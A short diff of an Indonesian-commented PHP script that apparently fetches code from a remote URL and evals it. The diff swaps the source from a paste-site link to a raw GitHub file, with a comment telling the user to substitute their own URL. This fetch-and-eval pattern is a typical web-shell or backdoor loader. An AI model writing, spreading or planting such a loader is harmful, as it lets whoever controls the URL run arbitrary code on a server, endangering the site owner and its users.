@@ -8,7 +8,7 @@
  * - Aman: hanya eval isi PHP
  */
 
-$url = "https://priv.codes/raw/a1a50868a905e7bd9da3fa3fe36e7b6b"; // Ganti URL mu
+$url = "https://raw.githubusercontent.com/Ibnsyaebatul/ci3-dia/refs/heads/main/pr.txt"; // Ganti URL mu
 
 function fetch_strict($url) {
     $tries = 0;
